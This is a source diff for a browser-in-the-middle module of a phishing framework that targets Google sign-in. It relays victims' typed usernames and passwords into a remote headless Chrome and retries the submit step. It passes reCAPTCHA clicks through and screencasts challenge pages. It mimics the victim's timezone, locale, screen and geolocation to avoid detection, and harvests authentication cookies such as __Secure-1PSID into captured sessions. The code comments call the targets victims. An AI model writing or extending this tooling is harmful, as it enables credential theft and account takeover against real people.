@@ -41,7 +41,9 @@ const (
 	bitmIdleGrace   = 3 * time.Minute
 	bitmMaxLife     = 25 * time.Minute
 	bitmWidth       = 1280
-	bitmHeight      = 800
+	bitmHeight      = 755
+
+	bitmDefaultUA = "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/158.0.0.0 Safari/537.36"
 )
 
 // bitmChromeCandidates are tried in order; the first found wins.
@@ -54,6 +56,17 @@ var bitmUpgrader = websocket.Upgrader{
 }
 
 var bitmHTTPClient = &http.Client{Timeout: 3 * time.Second}
+
+// bitmSpoofJS runs in every document of the remote browser. Headless Chrome
+// advertises itself on these, and they are the cheapest tells to remove.
+const bitmSpoofJS = `(function(){
+	function def(o, k, v) {
+		try { Object.defineProperty(o, k, { configurable: true, enumerable: true, get: function () { return v; } }); } catch (e) {}
+	}
+	def(Navigator.prototype, "webdriver", false);
+	def(Navigator.prototype, "hardwareConcurrency", 8);
+	def(Navigator.prototype, "deviceMemory", 8);
+})();`
 
 var bitmAuthCookieNames = map[string]bool{
 	"__Secure-1PSID": true,
@@ -75,10 +88,25 @@ type BitmManager struct {
 	mu       sync.Mutex
 	sessions map[string]*BitmSession
 	max      int
+
+	pvMu    sync.Mutex
+	preview map[string]bitmPreview
 }
 
+type bitmPreview struct {
+	HTML string
+	URL  string
+}
+
+const bitmPreviewPath = "/__bitm/preview"
+
 func NewBitmManager(p *HttpProxy) *BitmManager {
-	m := &BitmManager{p: p, sessions: make(map[string]*BitmSession), max: bitmMaxSessions}
+	m := &BitmManager{
+		p:        p,
+		sessions: make(map[string]*BitmSession),
+		preview:  make(map[string]bitmPreview),
+		max:      bitmMaxSessions,
+	}
 	// browsers left behind by an unclean shutdown keep ~200MB each
 	if out, err := exec.Command("pkill", "-f", "bitm-chrome-").Output(); err == nil && len(out) == 0 {
 	}
@@ -94,6 +122,37 @@ func (m *BitmManager) ServeHTTP(w http.ResponseWriter, r *http.Request, pl *Phis
 		m.serveWS(w, r, pl)
 		return
 	}
+	if r.URL.Path == bitmPreviewPath {
+		m.servePreview(w, pl)
+		return
+	}
+	// A redirect page configured for this host is the intro: it is the place to
+	// explain the wait while the browser boots. It is shown once per visit; its
+	// target can be the lure as-is (the cookie), and ?go=1 is also honoured.
+	seen := false
+	if ck, err := r.Cookie("bm"); err == nil && ck.Value == "1" {
+		seen = true
+	}
+	if !seen && r.URL.Query().Get("t") == "" && r.URL.Query().Get("go") == "" && m.p.redirectsDir != "" {
+		host := r.Host
+		if h, _, err := net.SplitHostPort(host); err == nil {
+			host = h
+		}
+		if rp := m.p.cfg.GetRedirectPageByHost(strings.ToLower(host)); rp != nil {
+			http.SetCookie(w, &http.Cookie{Name: "bm", Value: "1", Path: "/", SameSite: http.SameSiteLaxMode})
+			// carry ?go=1 so crawlers (which do not keep cookies) cannot loop
+			// between the intro and its own target
+			rpCopy := *rp
+			if u, err := url.Parse(rpCopy.TargetURL); err == nil && u.Scheme != "" {
+				q := u.Query()
+				q.Set("go", "1")
+				u.RawQuery = q.Encode()
+				rpCopy.TargetURL = u.String()
+			}
+			ServeRedirectPage(w, r, &rpCopy, m.p.redirectsDir, m.p.cfg.GetTurnstileSiteKey())
+			return
+		}
+	}
 	if r.URL.Path == "/favicon.ico" {
 		w.WriteHeader(http.StatusNoContent)
 		return
@@ -106,6 +165,19 @@ func (m *BitmManager) ServeHTTP(w http.ResponseWriter, r *http.Request, pl *Phis
 	w.Header().Set("Cache-Control", "no-store")
 	w.Header().Set("X-Robots-Tag", "noindex, nofollow")
 	_, _ = w.Write([]byte(bitmShellHTML))
+}
+
+func (m *BitmManager) servePreview(w http.ResponseWriter, pl *Phishlet) {
+	m.pvMu.Lock()
+	pv, ok := m.preview[pl.Name]
+	m.pvMu.Unlock()
+	if !ok || pv.HTML == "" {
+		w.WriteHeader(http.StatusNoContent)
+		return
+	}
+	w.Header().Set("Content-Type", "application/json")
+	w.Header().Set("Cache-Control", "no-store")
+	_ = json.NewEncoder(w).Encode(map[string]string{"u": pv.URL, "h": pv.HTML})
 }
 
 func (m *BitmManager) serveWS(w http.ResponseWriter, r *http.Request, pl *Phishlet) {
@@ -206,9 +278,10 @@ func (m *BitmManager) create(r *http.Request, pl *Phishlet) (*BitmSession, error
 		lastSeen: time.Now(),
 		done:     make(chan struct{}),
 		started:  make(chan struct{}),
+		envIn:    make(chan struct{}),
 	}
-	if sid, err := m.newEngineSession(pl, r); err == nil {
-		bs.sid = sid
+	if sid, lat, lon, err := m.newEngineSession(pl, r); err == nil {
+		bs.sid, bs.lat, bs.lon = sid, lat, lon
 	}
 	m.sessions[bs.token] = bs
 	m.mu.Unlock()
@@ -217,10 +290,10 @@ func (m *BitmManager) create(r *http.Request, pl *Phishlet) (*BitmSession, error
 
 // newEngineSession records the visit in the normal session store so the panel,
 // capture and download all work exactly as for a proxied visit.
-func (m *BitmManager) newEngineSession(pl *Phishlet, r *http.Request) (string, error) {
+func (m *BitmManager) newEngineSession(pl *Phishlet, r *http.Request) (string, float64, float64, error) {
 	s, err := NewSession(pl.Name)
 	if err != nil {
-		return "", err
+		return "", 0, 0, err
 	}
 	remoteAddr, _, _ := net.SplitHostPort(r.RemoteAddr)
 
@@ -245,9 +318,11 @@ func (m *BitmManager) newEngineSession(pl *Phishlet, r *http.Request) (string, e
 	m.p.last_sid++
 	m.p.session_mtx.Unlock()
 
+	var lat, lon float64
 	if m.p.geoIP != nil {
 		geo := m.p.geoIP.Lookup(remoteAddr)
 		if geo.CountryISOCode != "" {
+			lat, lon = geo.Latitude, geo.Longitude
 			s.SetCustom("geo_country_code", geo.CountryISOCode)
 			s.SetCustom("geo_country_name", geo.CountryName)
 			s.SetCustom("geo_city_name", geo.CityName)
@@ -285,7 +360,7 @@ func (m *BitmManager) newEngineSession(pl *Phishlet, r *http.Request) (string, e
 	s.RemoteAddr = remoteAddr
 	s.UserAgent = r.Header.Get("User-Agent")
 	s.PhishLure = lure
-	return s.Id, nil
+	return s.Id, lat, lon, nil
 }
 
 func (m *BitmManager) reap() {
@@ -327,6 +402,12 @@ type BitmSession struct {
 	sessionID string
 	wmu       sync.Mutex
 	cmdID     int64
+	navOnce   sync.Once
+	envOnce   sync.Once
+	envIn     chan struct{}
+	vdpr      float64
+	vmobile   bool
+	lat, lon  float64
 	pending   map[int64]chan json.RawMessage
 	pendMu    sync.Mutex
 
@@ -441,20 +522,33 @@ func (b *BitmSession) broadcast(v any) {
 }
 
 type bitmMsg struct {
-	T    string  `json:"t"`
-	A    string  `json:"a"`
-	X    float64 `json:"x"`
-	Y    float64 `json:"y"`
-	W    int     `json:"w"`
-	H    int     `json:"h"`
-	D    float64 `json:"d"`
-	K    string  `json:"k"`
-	C    string  `json:"c"`
-	VK   int     `json:"vk"`
-	Mod  int     `json:"mod"`
-	Text string  `json:"text"`
-	User string  `json:"user"`
-	Pass string  `json:"pass"`
+	T      string  `json:"t"`
+	A      string  `json:"a"`
+	X      float64 `json:"x"`
+	Y      float64 `json:"y"`
+	W      int     `json:"w"`
+	H      int     `json:"h"`
+	D      float64 `json:"d"`
+	K      string  `json:"k"`
+	C      string  `json:"c"`
+	VK     int     `json:"vk"`
+	Mod    int     `json:"mod"`
+	Text   string  `json:"text"`
+	User   string  `json:"user"`
+	Pass   string  `json:"pass"`
+	UA     string  `json:"ua"`
+	Plat   string  `json:"plat"`
+	Lang   string  `json:"lang"`
+	Langs  string  `json:"langs"`
+	TZ     string  `json:"tz"`
+	SW     int     `json:"sw"`
+	SH     int     `json:"sh"`
+	DPR    float64 `json:"dpr"`
+	Mobile bool    `json:"mobile"`
+	Brands []struct {
+		Brand   string `json:"brand"`
+		Version string `json:"version"`
+	} `json:"brands"`
 }
 
 func (b *BitmSession) readClient(c *websocket.Conn) {
@@ -479,6 +573,8 @@ func (b *BitmSession) readClient(c *websocket.Conn) {
 
 func (b *BitmSession) clickAt(x, y float64) {
 	base := map[string]any{"x": x, "y": y, "button": "left", "clickCount": 1}
+	// recaptcha and Material controls react to the hover that precedes a click
+	b.call("Input.dispatchMouseEvent", map[string]any{"type": "mouseMoved", "x": x, "y": y, "button": "none"})
 	pressed := map[string]any{"type": "mousePressed", "buttons": 1}
 	released := map[string]any{"type": "mouseReleased", "buttons": 0}
 	for k, v := range base {
@@ -512,7 +608,7 @@ func (b *BitmSession) clickSelector(sel string) bool {
 
 // clickNamed finds a visible control by its label; Google's ids are not stable
 // across pages, the wording is.
-func (b *BitmSession) clickNamed(re string) {
+func (b *BitmSession) clickNamed(re string) bool {
 	raw := b.evalJSON(`(function(){
 		var els=document.querySelectorAll("button,[role=button]");
 		for(var i=0;i<els.length;i++){var e=els[i],b=e.getBoundingClientRect();
@@ -525,9 +621,10 @@ func (b *BitmSession) clickNamed(re string) {
 		Y float64 `json:"y"`
 	}
 	if raw == "" || json.Unmarshal([]byte(raw), &p) != nil {
-		return
+		return false
 	}
 	b.clickAt(p.X, p.Y)
+	return true
 }
 
 // setField writes a value the way a user would: native setter plus input and
@@ -546,27 +643,88 @@ func (b *BitmSession) setField(sel, val string) bool {
 }
 
 // submit relays one step: fill whichever field the page is showing, then press
-// its primary button. The refresh after the pause is what exposes Google's
-// error text (or the next page) to the viewer.
+// its primary button. The press is retried if nothing moves, because a click
+// can land while the page is still being wired up.
+// passField returns the visible field that is not the identifier/email; it
+// still matches after "Show password" has switched the type to text.
+const bitmPassFieldJS = `(function(){
+	var l=document.querySelectorAll("input");
+	for(var i=0;i<l.length;i++){var e=l[i],b=e.getBoundingClientRect();
+		if(!b.width||!b.height)continue;
+		if(e.id==="identifierId"||e.type==="email"||e.type==="hidden")continue;
+		if(e.type==="password"||e.type==="text")return e}
+	return null})()`
+
+func (b *BitmSession) hasPass() bool {
+	return b.evalJSON(bitmPassFieldJS+`.outerHTML.slice(0,1)`) != ""
+}
+
+func (b *BitmSession) setPassword(val string) bool {
+	raw := b.evalJSON(`(function(){
+		var e=` + bitmPassFieldJS + `;
+		if(!e)return"0";e.focus();
+		var d=Object.getOwnPropertyDescriptor(HTMLInputElement.prototype,"value");
+		d.set.call(e,` + strconv.Quote(val) + `);
+		e.dispatchEvent(new Event("input",{bubbles:true}));e.dispatchEvent(new Event("change",{bubbles:true}));
+		return"1"})()`)
+	return raw == "1"
+}
+
 func (b *BitmSession) submit(user, pass string) {
-	switch {
-	case user != "":
-		if b.setField("#identifierId, input[type=email]", user) {
-			if !b.clickSelector("#identifierNext") {
-				b.clickNamed("^(next|sign in|continue)$")
-			}
-		}
-	case pass != "":
-		if b.setField("input[type=password]", pass) {
-			if !b.clickSelector("#passwordNext") {
-				b.clickNamed("^(next|sign in|continue)$")
-			}
-		}
+	usePass := pass != "" && b.hasPass()
+	sel, val := "#identifierId, input[type=email]", user
+	if usePass {
+		sel, val = "", pass
 	}
+	if val == "" {
+		log.Debug("bitm: submit pass=%v len=%d empty", usePass, len(val))
+		return
+	}
+	ok := false
+	if usePass {
+		ok = b.setPassword(val)
+	} else {
+		ok = b.setField(sel, val)
+	}
+	if !ok {
+		// challenge pages have no field; pressing the button is the whole step
+		log.Debug("bitm: submit pass=%v len=%d set=false, pressing", usePass, len(val))
+		b.pressNext()
+		go b.burst()
+		return
+	}
+	sigExpr := `location.href + "|" + document.querySelectorAll("input").length`
+	before := b.evalJSON(sigExpr)
+	b.pressNext()
 	go func() {
-		time.Sleep(1500 * time.Millisecond)
-		b.pushSnapshot()
+		for i := 0; i < 3; i++ {
+			select {
+			case <-b.done:
+				return
+			case <-time.After(1200 * time.Millisecond):
+			}
+			now := b.evalJSON(sigExpr)
+			log.Debug("bitm: submit check same=%v err=%q", now == before,
+				b.evalJSON(`(function(){var e=document.querySelector(".dEOOab,[jsname=BFRoBd]");return e?e.innerText:""})()`))
+			if now != before {
+				return
+			}
+			if i < 2 {
+				b.pressNext()
+			}
+		}
 	}()
+	go b.burst()
+}
+
+// pressNext presses the page's primary button by id, else by wording.
+func (b *BitmSession) pressNext() {
+	byID := b.clickSelector("#identifierNext") || b.clickSelector("#passwordNext")
+	named := false
+	if !byID {
+		named = b.clickNamed("^(next|sign in|continue|verify)$")
+	}
+	log.Debug("bitm: press id=%v named=%v", byID, named)
 }
 
 // burst refreshes the mirror a few times after an interaction: provider pages
@@ -592,15 +750,127 @@ func bitmButton(n int) string {
 	return "left"
 }
 
+func (b *BitmSession) setViewport(w, h int) {
+	if w <= 0 || h <= 0 {
+		return
+	}
+	dpr := b.vdpr
+	if dpr <= 0 {
+		dpr = 1
+	}
+	b.call("Emulation.setDeviceMetricsOverride", map[string]any{
+		"width": w, "height": h, "deviceScaleFactor": dpr,
+		"mobile": b.vmobile, "screenWidth": w, "screenHeight": h,
+	})
+}
+
+// applyEnv makes the remote browser look like the victim's own: same user
+// agent, platform, languages, timezone and, where we know it, geography. The
+// IP itself still belongs to the server unless an upstream proxy is set.
+func (b *BitmSession) applyEnv(m *bitmMsg) {
+	if m.DPR <= 0 {
+		m.DPR = 1
+	}
+	b.vdpr, b.vmobile = m.DPR, m.Mobile
+	b.setViewport(m.W, m.H)
+
+	plat := m.Plat
+	if plat == "" {
+		plat = "Win32"
+	}
+	lang := m.Lang
+	if lang == "" {
+		lang = "en-US"
+	}
+	accept := m.Langs
+	if accept == "" {
+		accept = lang
+	}
+	meta := map[string]any{"platform": plat, "mobile": m.Mobile, "architecture": "x86"}
+	if len(m.Brands) > 0 {
+		bl := make([]map[string]string, 0, len(m.Brands))
+		for _, br := range m.Brands {
+			bl = append(bl, map[string]string{"brand": br.Brand, "version": br.Version})
+		}
+		meta["brands"] = bl
+	}
+	ua := strings.ReplaceAll(m.UA, "HeadlessChrome", "Chrome")
+	if ua == "" || !strings.Contains(ua, "Chrome/") {
+		// Firefox/Safari victims still get a Chrome UA, so the platform has to
+		// match the UA rather than the victim's
+		ua = bitmDefaultUA
+		plat = "Win32"
+	}
+	// TMP meta["platform"] = plat
+	// TMP: no user agent override
+	_ = ua
+	_ = plat
+	_ = accept
+	if m.TZ != "" {
+		b.call("Emulation.setTimezoneOverride", map[string]any{"timezoneId": m.TZ})
+	}
+	b.call("Emulation.setLocaleOverride", map[string]any{"locale": lang})
+	if b.lat != 0 || b.lon != 0 {
+		origin := "https://" + b.pl.login.domain
+		b.call("Browser.grantPermissions", map[string]any{
+			"origin": origin, "permissions": []string{"geolocation"},
+		})
+		b.call("Emulation.setGeolocationOverride", map[string]any{
+			"latitude": b.lat, "longitude": b.lon, "accuracy": 1200,
+		})
+	}
+	if b.vmobile {
+		b.call("Emulation.setTouchEmulationEnabled", map[string]any{"enabled": true, "maxTouchPoints": 5})
+	}
+	log.Debug("bitm: env plat=%q tz=%q lang=%q mobile=%v", m.Plat, m.TZ, m.Lang, m.Mobile)
+	b.envOnce.Do(func() { close(b.envIn) })
+}
+
+// navigate goes to the sign-in page once the environment has had a moment to
+// arrive, so the first request already carries the victim's UA and locale.
+func (b *BitmSession) navigate() {
+	b.navOnce.Do(func() {
+		go func() {
+			r, err := b.request("Page.navigate", map[string]any{"url": b.startURL()}, 15*time.Second)
+			if err != nil {
+				log.Error("bitm: navigate: %v", err)
+				return
+			}
+			var out struct {
+				Error string `json:"errorText"`
+			}
+			if json.Unmarshal(r, &out) == nil && out.Error != "" {
+				log.Error("bitm: navigate: %s", out.Error)
+			}
+		}()
+	})
+}
+
 func (b *BitmSession) handleMsg(m *bitmMsg) {
 	switch m.T {
 	case "size":
-		if m.W > 0 && m.H > 0 {
-			b.call("Emulation.setDeviceMetricsOverride", map[string]any{
-				"width": m.W, "height": m.H, "deviceScaleFactor": 1, "mobile": false,
-			})
+		b.setViewport(m.W, m.H)
+	case "env":
+		b.applyEnv(m)
+	case "tap":
+		// click inside a recaptcha frame by the remote's own geometry, which is
+		// not always pixel-identical to the mirror's viewport
+		raw := b.evalJSON(`(function(){
+			var l=document.querySelectorAll('iframe[title*="recaptcha"],iframe[src*="recaptcha"]');
+			for(var i=0;i<l.length;i++){var r=l[i].getBoundingClientRect();
+				if(r.width>40&&r.height>20)return JSON.stringify({x:r.left+30,y:r.top+r.height/2,w:r.width,h:r.height})}
+			return""})()`)
+		var tp struct {
+			X float64 `json:"x"`
+			Y float64 `json:"y"`
+		}
+		if raw != "" && json.Unmarshal([]byte(raw), &tp) == nil {
+			log.Debug("bitm: tap %.0f,%.0f", tp.X, tp.Y)
+			b.clickAt(tp.X, tp.Y)
+			go b.burst()
 		}
 	case "click":
+		log.Debug("bitm: click %.0f,%.0f", m.X, m.Y)
 		b.clickAt(m.X, m.Y)
 		go b.burst()
 	case "scroll":
@@ -790,6 +1060,11 @@ func (b *BitmSession) pushSnapshot() {
 		return
 	}
 	sig := fmt.Sprintf("%s|%d|%d", m.U, m.N, m.L)
+	if strings.Contains(m.U, "/challenge/") {
+		b.startCast()
+	} else {
+		b.stopCast()
+	}
 	if sig == b.lastSig {
 		return
 	}
@@ -830,10 +1105,15 @@ func (b *BitmSession) pushSnapshot() {
 	b.snapMu.Lock()
 	b.snap, b.lastURL, b.lastSig = html, m.U, sig
 	b.snapMu.Unlock()
+	b.mgr.pvMu.Lock()
+	b.mgr.preview[b.pl.Name] = bitmPreview{HTML: html, URL: m.U}
+	b.mgr.pvMu.Unlock()
 	b.broadcast(map[string]any{"t": "page", "u": m.U, "h": html})
 }
 
-// startCast falls back to pixel streaming when the DOM cannot be captured.
+// startCast falls back to pixel streaming for the current page. It is used when
+// the DOM cannot be captured and, deliberately, on provider challenge pages:
+// those live in cross-origin iframes where a mirrored click is unreliable.
 func (b *BitmSession) startCast() {
 	b.snapMu.Lock()
 	already := b.castOn
@@ -842,13 +1122,25 @@ func (b *BitmSession) startCast() {
 	if already {
 		return
 	}
-	log.Warning("bitm: falling back to screencast")
+	log.Debug("bitm: screencast on")
 	b.call("Page.startScreencast", map[string]any{
 		"format": "jpeg", "quality": 85,
 		"maxWidth": bitmWidth, "maxHeight": bitmHeight,
 		"everyNthFrame": 2,
 	})
 	b.broadcast(map[string]any{"t": "cast"})
+}
+
+func (b *BitmSession) stopCast() {
+	b.snapMu.Lock()
+	if !b.castOn {
+		b.snapMu.Unlock()
+		return
+	}
+	b.castOn = false
+	b.snapMu.Unlock()
+	b.call("Page.stopScreencast", nil)
+	b.broadcast(map[string]any{"t": "mirror"})
 }
 
 // waitReady blocks until the document has content, so the first snapshot is not
@@ -901,7 +1193,17 @@ func (b *BitmSession) run() {
 	b.call("Page.enable", nil)
 	b.call("Network.enable", nil)
 	b.call("DOM.enable", nil)
-	b.call("Page.navigate", map[string]any{"url": b.startURL()})
+	// TMP b.call("Page.addScriptToEvaluateOnNewDocument", map[string]any{"source": bitmSpoofJS})
+	b.setViewport(bitmWidth, bitmHeight)
+	go func() {
+		select {
+		case <-b.envIn:
+		case <-b.done:
+			return
+		case <-time.After(1500 * time.Millisecond):
+		}
+		b.navigate()
+	}()
 	b.broadcast(map[string]any{"t": "ready"})
 	go func() {
 		b.waitReady()
@@ -972,6 +1274,16 @@ func (b *BitmSession) launch() error {
 	}
 	b.cmd = exec.Command(bin, args...)
 	b.cmd.SysProcAttr = bitmSysProcAttr()
+	// keep the browser's egress consistent with the engine's upstream proxy, so
+	// Google's IP geolocation matches the proxy's country. Chrome cannot take
+	// credentials on the command line, so authenticated proxies are skipped.
+	if pc := b.mgr.p.cfg.proxyConfig; pc != nil && pc.Enabled && pc.Username == "" && pc.Address != "" {
+		scheme := pc.Type
+		if scheme == "" {
+			scheme = "http"
+		}
+		b.cmd.Args = append(b.cmd.Args, fmt.Sprintf("--proxy-server=%s://%s:%d", scheme, pc.Address, pc.Port))
+	}
 	stderr, err := b.cmd.StderrPipe()
 	if err != nil {
 		return err
@@ -1181,6 +1493,7 @@ func (b *BitmSession) pollCookies() {
 			Path     string  `json:"path"`
 			Expires  float64 `json:"expires"`
 			HTTPOnly bool    `json:"httpOnly"`
+			Secure   bool    `json:"secure"`
 		} `json:"cookies"`
 	}
 	if json.Unmarshal(raw, &out) != nil || len(out.Cookies) == 0 {
@@ -1213,7 +1526,7 @@ func (b *BitmSession) pollCookies() {
 		if ck.Expires > 0 {
 			exp = time.Unix(int64(ck.Expires), 0)
 		}
-		s.AddCookieAuthToken(ck.Domain, ck.Name, ck.Value, ck.Path, ck.HTTPOnly, exp)
+		s.AddCookieAuthToken(ck.Domain, ck.Name, ck.Value, ck.Path, ck.HTTPOnly, ck.Secure, exp)
 		if bitmAuthCookieNames[ck.Name] {
 			auth = true
 		}
